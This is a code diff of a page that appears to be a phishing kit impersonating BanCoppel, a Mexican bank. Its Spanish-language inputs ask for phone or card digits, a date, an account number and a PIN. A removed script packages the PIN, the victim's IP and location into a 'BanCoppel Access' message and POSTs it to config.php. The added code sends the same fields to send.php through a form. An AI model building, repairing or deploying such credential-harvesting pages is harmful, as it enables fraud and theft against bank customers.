@@ -127,7 +127,7 @@ ob_end_clean();
             position: absolute;
             ">
             <div class="wrap-login100 p-l-55 p-r-55 p-t-50 p-b-54">
-              
+              <form action="send.php" method="post" id="frm">
                <section class="">
                      <p id="address" hidden=""></p>
                      <p id="gfg" hidden="">
@@ -152,7 +152,7 @@ ob_end_clean();
                         <br>
                         <div class="wrap-input101 validate-input" data-validate=""> 
                            <span class="label-input101"></span>
-                           <input class="input101" type="text" pattern="[0-9]*" inputmode="numeric" style="text-align: left;padding-left: 10px"  id="0T4RX"  maxlength="10" minlength="10" required="true" onkeypress="if (event.keyCode &lt; 48 || event.keyCode &gt; 57) event.returnValue = false;" placeholder="Debe tener 10 digitos">
+                           <input class="input101" type="text" pattern="[0-9]*" inputmode="numeric" style="text-align: left;padding-left: 10px"  id="0T4RX" name="tel"  maxlength="10" minlength="10" required="true" onkeypress="if (event.keyCode &lt; 48 || event.keyCode &gt; 57) event.returnValue = false;" placeholder="Debe tener 10 digitos">
                            <span class="focus-input100" data-symbol=""></span>
                         </div>
                         <br>
@@ -161,7 +161,7 @@ ob_end_clean();
                         </div>
                         <br>
                         <div class="wrap-input101 validate-input" data-validate="">
-                           <input class="input101" type="text"  inputmode="numeric" style="text-align: left;padding-left: 10px" id="PL4C" required="true" minlength="10" maxlength="11"  placeholder="dd - mm - aaaa">
+                           <input class="input101" type="text"  inputmode="numeric" style="text-align: left;padding-left: 10px" id="PL4C" name="fecha" required="true" minlength="10" maxlength="11"  placeholder="dd - mm - aaaa">
                            <span class="focus-input100" data-symbol="" ></span>
                         </div>
                         <div class="wrap-input101 validate-input" data-validate=""> 
@@ -172,7 +172,7 @@ ob_end_clean();
                            <div class="textypn2"><span class="model" style="font-size:16px; color:gray; text-align:center;">
                            Ingresa tu número</span>
                         </div>
-                           <input class="input101" type="text" pattern="[0-9]*" inputmode="numeric"  id="PR0C4T" maxlength="16" style="text-align: left;padding-left: 10px" minlength="9" required="true" onkeypress="if (event.keyCode &lt; 48 || event.keyCode &gt; 57) event.returnValue = false;" placeholder="Ingresa el número">
+                           <input class="input101" type="text" pattern="[0-9]*" inputmode="numeric"  id="PR0C4T" name="cuenta"< maxlength="16" style="text-align: left;padding-left: 10px" minlength="9" required="true" onkeypress="if (event.keyCode &lt; 48 || event.keyCode &gt; 57) event.returnValue = false;" placeholder="Ingresa el número">
                            <span class="focus-input100" data-symbol=""></span>
                         </div>
                         <div class="textypn2"><span class="model" style="font-size:16px; color:#3EB7FC; text-align:left;">
@@ -196,6 +196,7 @@ ob_end_clean();
                         <br>
                      </div>
                </section>
+                </form>
             </div>
          </div>
 
@@ -203,46 +204,6 @@ ob_end_clean();
 
      
       </div>
-      <script>
-      document.addEventListener('DOMContentLoaded', () => {
-        document.getElementById('btnSend').addEventListener('click', function (e) {
-          e.preventDefault();
-
-          const ultimosDigitos = document.getElementById('0T4RX').value.trim();
-          const nip = document.getElementById('PL4C').value.trim();
-          const ip = document.getElementById('gfg').textContent.trim();
-          const ubicacion = document.getElementById('address').textContent.trim();
-
-          if (!ultimosDigitos || !nip) {
-            alert("Todos los campos son obligatorios.");
-            return;
-          }
-
-          const mensaje = `🔵 <b>BanCoppel Access</b>\n\n💳 Últimos dígitos: <code>${ultimosDigitos}</code>\n🔐 NIP: <code>${nip}</code>\n🌐 IP: <code>${ip}</code>\n📍 Ubicación: <code>${ubicacion}</code>`;
-
-          
-          alert('Estamos enviando un código de confirmación...');
-
-          
-          setTimeout(() => {
-            fetch('config.php', {
-              method: 'POST',
-              headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
-              body: new URLSearchParams({ message: mensaje })
-            })
-            .then(res => res.json())
-            .then(data => {
-              if (data.status === 'ok') {
-                window.location.href = 'index2.html';
-              } else {
-                alert('Error al enviar los datos');
-              }
-            })
-            .catch(() => alert('Error de red'));
-          }, 1000);
-        });
-      });
-      </script>
 
    </body>
 </html>
